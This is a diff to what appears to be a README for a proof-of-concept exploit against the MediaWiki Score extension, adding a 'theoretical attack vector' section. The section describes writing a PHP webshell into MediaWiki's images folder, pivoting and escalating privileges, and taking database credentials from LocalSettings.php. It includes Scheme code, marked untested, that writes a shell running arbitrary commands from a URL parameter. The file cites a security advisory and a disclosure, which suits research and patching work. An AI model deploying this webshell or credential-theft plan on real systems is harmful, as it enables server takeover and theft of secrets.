@@ -18,3 +18,13 @@ This is not a formatted list, and I'm not happy about it either.
 * [Score extension Security Advisory](https://www.mediawiki.org/wiki/Extension:Score/2021_security_advisory).
 * [LilyPond security disclosure](https://phabricator.wikimedia.org/T257062) on WikiMedia's phabricator instance.
 * [LilyPond source code mirror](https://github.com/lilypond/lilypond) on GitHub.
+
+## Theoretical attack vector
+It may be possible, using the proof of concept exploit, to upload a webshell into a directory writable by the www-data user. In stock MediaWiki, this would most likely be the images folder. You can then access this webshell to pivot throughout the system, and possibly perform privilege escalation. An immediately plausible target from this point is the database user and password available through the LocalSettings.php file, which may provide many interesting secrets.
+
+Untested Scheme code:
+```scheme
+(call-with-output-file /srv/mediawiki/w/images/shell.php
+  (lambda (output-port)
+    (write-string "<html><pre><?php system($_GET[\"stuff\"]); ?></pre></html>" output-port)))
+```
